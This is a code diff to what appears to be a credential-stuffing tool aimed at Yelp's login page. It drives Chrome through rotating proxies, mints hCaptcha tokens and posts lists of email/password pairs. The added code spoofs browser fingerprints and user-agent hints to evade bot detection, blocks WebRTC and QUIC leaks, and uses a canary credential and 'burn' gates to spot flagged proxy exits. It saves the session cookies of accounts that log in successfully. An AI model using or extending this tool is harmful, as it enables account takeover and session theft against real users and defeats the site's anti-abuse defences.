@@ -31,6 +31,28 @@ const PACE = parseInt(process.env.PACE || '0', 10);            // 0 = no global 
 const BUDGET = parseInt(process.env.BUDGET || '250', 10);      // POSTs per sticky IP (250 measured clean)
 const RELOAD_EVERY = parseInt(process.env.RELOAD_EVERY || '100', 10); // rehydrate page every N POSTs; 0 = off
 
+// --- fingerprint parity (shared with browser/loginfarm.js) -----------------
+// Defaults bake in the clean-reference (may-a) values so any shell/daemon gets
+// them even when FP_* env vars are absent; set FP_PARITY=0 to disable.
+const FP_DISABLED = process.env.FP_PARITY === '0';
+// Old helper scripts left the broken 158/1024x768/pointer-spoof values in user
+// environment variables. Ignore that legacy set; the baked reference identity wins.
+const FP_LEGACY_ENV = process.env.FP_UA_VER === '158' || process.env.FP_SCREEN === '1024x768x892x553';
+const FP_ENV = FP_LEGACY_ENV ? {} : process.env;
+const FP = FP_DISABLED ? { hc: '', dm: '', tp: '', outer: '', screen: '', uaVer: '', uaFull: '', uaPlatformVer: '', blink: '' } : {
+  hc: FP_ENV.FP_HC || '2',
+  dm: FP_ENV.FP_DM || '4',
+  tp: FP_ENV.FP_TP !== undefined && FP_ENV.FP_TP !== '' ? FP_ENV.FP_TP : '0',
+  outer: FP_ENV.FP_OUTER || '900x700',
+  screen: FP_ENV.FP_SCREEN || '1920x1080x884x549',
+  uaVer: FP_ENV.FP_UA_VER || '159',
+  uaFull: FP_ENV.FP_UA_FULL || '159.0.8154.59',
+  uaPlatformVer: FP_ENV.FP_UA_PLATFORM_VER || '12.0.0',
+  // Pointer/hover must stay native desktop: spoofing them to "none" is a bot signal.
+  blink: FP_ENV.FP_BLINK && FP_ENV.FP_BLINK !== 'availablePointerTypes=1,primaryPointerType=1,availableHoverTypes=1,primaryHoverType=1' ? FP_ENV.FP_BLINK : '',
+};
+const CANARY_FIRST = process.env.CANARY_FIRST === '1';
+
 // --- bandwidth knobs -------------------------------------------------------
 // Every byte Chrome pulls is paid for by the metered proxy. The login page ships
 // images, fonts, media and analytics that the captcha flow never touches, so drop
@@ -146,14 +168,17 @@ const lanes = HOSTS.map((host, idx) => ({
   rec({ event: 'bw', noMedia: NO_MEDIA, blockUrls: BLOCK_URLS.length, cacheMB: CACHE_MB });
   const chrome = spawn(process.env.CHROME || 'C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe', [
     '--no-first-run', '--no-default-browser-check', '--disable-blink-features=AutomationControlled',
-    '--window-size=900,700', '--lang=en-US', '--user-data-dir=' + udd,
+    '--window-size=' + (process.env.WIN_SIZE || '900,700'), '--lang=' + (process.env.LOCALE || 'en-US'), '--user-data-dir=' + udd,
+    '--disable-quic', '--force-webrtc-ip-handling-policy=disable_non_proxied_udp',
     // Throttled timers on a backgrounded window freeze the hCaptcha poll, so mint()
     // only returns via the 40 s CDP timeout with an empty token (see PITFALLS 27).
     '--disable-background-timer-throttling', '--disable-backgrounding-occluded-windows',
     '--disable-renderer-backgrounding',
     '--disable-features=CalculateNativeWinOcclusion,IntensiveWakeUpThrottling,Prerender2,SpeculationRulesPrefetch',
     // Bandwidth: no images, no webfonts, capped persistent disk cache.
-    '--blink-settings=imagesEnabled=false', '--disable-remote-fonts',
+    // Blink pointer/hover parity with the clean reference (may-a) is baked in;
+    // set FP_PARITY=0 to disable.
+    '--blink-settings=' + ((FP_DISABLED || !FP.blink) ? 'imagesEnabled=false' : `imagesEnabled=false,${FP.blink}`), '--disable-remote-fonts',
     ...(CACHE_MB > 0 ? ['--disk-cache-dir=' + CDD, '--disk-cache-size=' + (CACHE_MB * 1024 * 1024), '--media-cache-size=1'] : []),
     '--proxy-server=http://127.0.0.1:' + LP, '--remote-debugging-port=' + CP,
     'about:blank'
@@ -215,6 +240,40 @@ const lanes = HOSTS.map((host, idx) => ({
     // answer every row with email 2FA instead of comparing the password.
     if (process.env.TZID) { try { await sendS(lane, 'Emulation.setTimezoneOverride', { timezoneId: process.env.TZID }); } catch (e) {} }
     if (process.env.LOCALE) { try { await sendS(lane, 'Emulation.setLocaleOverride', { locale: process.env.LOCALE }); } catch (e) {} }
+    // Fingerprint parity overrides (same baked defaults as browser/loginfarm.js;
+    // FP_PARITY=0 disables). Without these Yelp answers every row with link_device.
+    if (FP.screen) {
+      try {
+        const p = FP.screen.split('x').map(Number);
+        if (p.length === 4 && p.every(Number.isFinite)) {
+          await sendS(lane, 'Emulation.setDeviceMetricsOverride', { width: p[2], height: p[3], screenWidth: p[0], screenHeight: p[1], deviceScaleFactor: 1, mobile: false });
+        }
+      } catch (e) {}
+    }
+    const fpJs = [];
+    if (FP.hc) fpJs.push(`try{Object.defineProperty(Navigator.prototype,'hardwareConcurrency',{get:function(){return ${parseInt(FP.hc, 10)};},configurable:true});}catch(e){}`);
+    if (FP.dm) fpJs.push(`try{Object.defineProperty(Navigator.prototype,'deviceMemory',{get:function(){return ${parseInt(FP.dm, 10)};},configurable:true});}catch(e){}`);
+    if (FP.tp !== '') fpJs.push(`try{Object.defineProperty(Navigator.prototype,'maxTouchPoints',{get:function(){return ${parseInt(FP.tp, 10)};},configurable:true});}catch(e){}`);
+    if (FP.outer) {
+      const oo = FP.outer.split('x').map(Number);
+      if (oo.length === 2 && oo.every(Number.isFinite)) fpJs.push(`try{Object.defineProperty(window,'outerWidth',{get:function(){return ${oo[0]};},configurable:true});Object.defineProperty(window,'outerHeight',{get:function(){return ${oo[1]};},configurable:true});}catch(e){}`);
+    }
+    if (fpJs.length) { try { await sendS(lane, 'Page.addScriptToEvaluateOnNewDocument', { source: fpJs.join('') }); } catch (e) {} }
+    if (FP.uaVer) {
+      try {
+        const v = String(parseInt(FP.uaVer, 10));
+        const full = FP.uaFull || (v + '.0.0.0');
+        await sendS(lane, 'Network.setUserAgentOverride', {
+          userAgent: `Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/${v}.0.0.0 Safari/537.36`,
+          acceptLanguage: 'en-US,en', platform: 'Win32',
+          userAgentMetadata: {
+            brands: [{ brand: 'Google Chrome', version: v }, { brand: 'Not/A)Brand', version: '8' }, { brand: 'Chromium', version: v }],
+            fullVersionList: [{ brand: 'Google Chrome', version: full }, { brand: 'Not/A)Brand', version: '8.0.0.0' }, { brand: 'Chromium', version: full }],
+            fullVersion: full, platform: 'Windows', platformVersion: FP.uaPlatformVer || '12.0.0', architecture: 'x86', model: '', mobile: false, bitness: '64', wow64: false,
+          },
+        });
+      } catch (e) {}
+    }
     await sendS(lane, 'Page.bringToFront', {});
     if (NO_MEDIA) {
       try {
@@ -240,7 +299,7 @@ const lanes = HOSTS.map((host, idx) => ({
   // A logged-out in-place reload keeps SPA state and often never rebuilds the form.
   // Open a clean tab on /login/ instead (same profile = cookies already logged out).
   async function freshTab(lane) {
-    const c = await send('Target.createTarget', { url: lane.base + '/login/' });
+    const c = await send('Target.createTarget', { url: 'about:blank' });
     if (!c || !c.result || !c.result.targetId) return false;
     const a = await send('Target.attachToTarget', { targetId: c.result.targetId, flatten: true });
     if (!a || !a.result) return false;
@@ -249,6 +308,7 @@ const lanes = HOSTS.map((host, idx) => ({
     lane.csrf = '';
     if (oldTid) { try { await send('Target.closeTarget', { targetId: oldTid }); } catch (e) {} }
     await setupTab(lane);
+    try { await sendS(lane, 'Page.navigate', { url: lane.base + '/login/' }); } catch (e) {}
     return true;
   }
 
@@ -260,6 +320,13 @@ const lanes = HOSTS.map((host, idx) => ({
       const keep = a === 0 && keepFirst;
       if (!keep) await sendS(lane, 'Page.navigate', { url: lane.base + '/login/' });
       // A kept page gets a short probe only: if it is not ready, reload instead of waiting.
+      // keepFirst is set for the initial hydrated page (after probe), so probe FP here once.
+      if (keep || a === 0) {
+        try {
+          const fpNow = await ev(lane, `JSON.stringify({hc:navigator.hardwareConcurrency,dm:navigator.deviceMemory,tp:navigator.maxTouchPoints,sw:screen.width,sh:screen.height,iw:innerWidth,ih:innerHeight,ow:outerWidth,oh:outerHeight,uad:navigator.userAgentData&&navigator.userAgentData.platformVersion,ua:navigator.userAgent,ptr:matchMedia('(pointer:none)').matches,hv:matchMedia('(hover:none)').matches,dark:matchMedia('(prefers-color-scheme: dark)').matches})`);
+          if (fpNow) rec({ event: 'fp', info: fpNow });
+        } catch (e) {}
+      }
       for (let k = 0; k < (keep ? 2 : 20); k++) {
         await sleep(1000);
         const s = await ev(lane, `JSON.stringify({f:!!document.getElementById('ajax-login'),h:!!window.hcaptcha,l:document.documentElement.outerHTML.length,u:location.pathname,t:(document.title||'').slice(0,40)})`);
@@ -393,10 +460,12 @@ const lanes = HOSTS.map((host, idx) => ({
   }
 
   let validated = 0, success = 0, unable = 0, link = 0, closed = 0, unknown = 0, r429 = 0, r403 = 0, r407 = 0, tokFail = 0, posted = 0;
+  let linkDevice = 0, linkDelivery = 0, abandonReason = null;
   const successes = [], msAll = [], tokAll = [], postAll = [];
+  const recentOutcomes = [];
   let blocked = false;
   let postPath = POST_PATH;
-  let sinceReload = 0, reloads = 0, unresolved = 0, rearms = 0, badStreak = 0;
+  let sinceReload = 0, reloads = 0, unresolved = 0, rearms = 0, badStreak = 0, linkStreak = 0;
 
   for (let i = 0; i < creds.length && !blocked; i++) {
     if (Date.now() - t0 > MAXT) { rec({ event: 'timecap', at: i }); break; }
@@ -512,10 +581,14 @@ const lanes = HOSTS.map((host, idx) => ({
         }
         unresolved++;
         rec({ event: 'row_unresolved', at: i + 1, email: c.email, why: 'route' });
+        if (CANARY_FIRST && i === 0) { abandonReason = 'canary_route_noise'; blocked = true; break; }
         fin = true;
         break;
       }
-      const isLink = !isInvalid && (!!(js && (js.require_link || js.magic_link) && !isSuccess) || (/login link|magic link|confirm it/i.test(text) && !isMagicNoise));
+      const isLinkDevice = !isInvalid && !isMagicNoise && (/confirm it'?s really you|sent an email with a login link|login_two_factor/i.test(text));
+      const isLinkDelivery = !isInvalid && !isMagicNoise && (/trouble sending a login link/i.test(text));
+      const isLink = !isInvalid && (isLinkDevice || isLinkDelivery || !!(js && (js.require_link || js.magic_link) && !isSuccess) || (/login link|magic link|confirm it/i.test(text) && !isMagicNoise));
+      const linkKind = !isLink ? 'none' : (isLinkDelivery ? 'delivery' : 'device');
 
       // A token-less request is never posted (guard above), so `unable` here means the
       // server refused a real token. Retry once before spending a verdict slot.
@@ -526,16 +599,44 @@ const lanes = HOSTS.map((host, idx) => ({
       }
 
       if (isSuccess) success++; else if (isClosed) closed++; else if (isInvalid) validated++;
-      else if (isUnable) unable++; else if (isLink) link++; else unknown++;
+      else if (isUnable) unable++;
+      else if (isLink) {
+        link++;
+        if (linkKind === 'delivery') linkDelivery++; else linkDevice++;
+      } else unknown++;
 
-      // Burned-exit gate: three link/unable rows with zero password comparisons inside the
-      // first 12 POSTs means Yelp is not comparing credentials. Kill the session before it
-      // burns the rest of the chunk; run-all re-queues the rows that got no record.
+      // Session burn gates. link_delivery is account/email-delivery level and must
+      // never burn a clean session; device-link and unable indicate exit risk.
       if (isLink || isUnable) badStreak++; else if (isSuccess || isClosed || isInvalid) badStreak = 0;
-      if (process.env.GATE !== '0' && posted >= 4 && posted <= 12 && (success + validated + closed) === 0 && (link + unable) >= 3) {
-        rec({ event: 'session_bad', at: i + 1, posted, link, unable });
-        blocked = true;
-        break;
+      if (isLinkDevice) linkStreak++; else if (isSuccess || isClosed || isInvalid || isLinkDelivery) linkStreak = 0;
+      const outcome = isSuccess ? 'valid' : isClosed ? 'closed' : isInvalid ? 'invalid' : isLinkDevice ? 'link_device' : isLinkDelivery ? 'link_delivery' : isUnable ? 'unable' : 'unknown';
+      recentOutcomes.push(outcome);
+      if (recentOutcomes.length > 30) recentOutcomes.shift();
+      if (process.env.GATE !== '0') {
+        const comparisons = success + validated + closed;
+        const decisions = recentOutcomes.length;
+        const deviceLinks = recentOutcomes.filter(x => x === 'link_device').length;
+        let burn = null;
+        if (CANARY_FIRST && i === 0) {
+          // Known-invalid canary credential must be compared and rejected. Anything
+          // else (link_device/link_delivery/unknown) means this exit is not clean:
+          // abort after this single POST so no real rows are ever posted on it.
+          if (!(isInvalid || isSuccess || isClosed)) burn = 'canary_not_clean';
+        } else if (comparisons === 0 && decisions >= 2 && deviceLinks >= 2) {
+          burn = 'no_comparison_link2';
+        } else if (posted >= 4 && posted <= 30 && comparisons === 0 && (linkDevice + unable) >= 3) {
+          burn = 'early_no_comparison';
+        } else if (decisions >= 5 && deviceLinks / decisions >= 0.6) {
+          burn = 'link_ratio';
+        } else if (linkStreak >= 4) {
+          burn = 'link_streak';
+        }
+        if (burn) {
+          abandonReason = burn;
+          rec({ event: 'session_bad', at: i + 1, posted, linkDevice, linkDelivery, link, unable, reason: burn });
+          blocked = true;
+          break;
+        }
       }
 
       let profileStatus = null, zss = null, cookieJar = null;
@@ -560,8 +661,8 @@ const lanes = HOSTS.map((host, idx) => ({
         successes.push({ email: c.email, lane: lane.host, profileStatus, zss });
         recSecret({ email: c.email, cookies: cookieJarObj });
       }
-      const verdict = verified ? 'valid' : isClosed ? 'closed' : isInvalid ? 'invalid' : isUnable ? 'unable' : isLink ? 'link' : 'unknown';
-      rec({ i: i + 1, email: c.email, lane: lane.host, status: r.status, verdict, success: verified, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, profileStatus, zss: zss ? zss.length : 0, zssLen, cookieSaved: verified && !!cookieJar, ms: tokMs + postMs });
+      const verdict = verified ? 'valid' : isClosed ? 'closed' : isInvalid ? 'invalid' : isUnable ? 'unable' : isLink ? (linkKind === 'delivery' ? 'link_delivery' : 'link_device') : 'unknown';
+      rec({ i: i + 1, email: c.email, lane: lane.host, status: r.status, verdict, linkKind: isLink ? linkKind : 'none', success: verified, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, profileStatus, zss: zss ? zss.length : 0, zssLen, cookieSaved: verified && !!cookieJar, ms: tokMs + postMs });
       fin = true;
 
       if (verified) {
@@ -615,9 +716,10 @@ const lanes = HOSTS.map((host, idx) => ({
   const avg = a => a.length ? Math.round(a.reduce((x, y) => x + y, 0) / a.length) : 0;
   finished = true;
   rec({ event: 'summary', mode: 'fast', processed: msAll.length, posted, validated, success, unable, link, closed, unknown,
-        r429, r403, r407, tokFail, blocked, paceSleepMs, avgTokMs: avg(tokAll), avgPostMs: avg(postAll), avgMs: avg(msAll),
+        linkDevice, linkDelivery, abandonReason, routeNoise: unresolved, tokFail,
+        r429, r403, r407, blocked, paceSleepMs, avgTokMs: avg(tokAll), avgPostMs: avg(postAll), avgMs: avg(msAll),
         bytes, mb: Math.round(bytes / 1048576 * 10) / 10, bytesPerPost: posted ? Math.round(bytes / posted) : 0,
-        secs: Math.round((Date.now() - t0) / 1000), successCount: successes.length,
+        secs: Math.round((Date.now() - t0) / 1000), successCount: successes.length, pageLoads: 1,
         path: postPath, paceRate, budget, reloads, unresolved,
         lanes: lanes.map(l => ({ host: l.host, ready: l.ready, dead: l.dead, posted: l.posted, r429: l.r429, tokFail: l.tokFail })) });
 
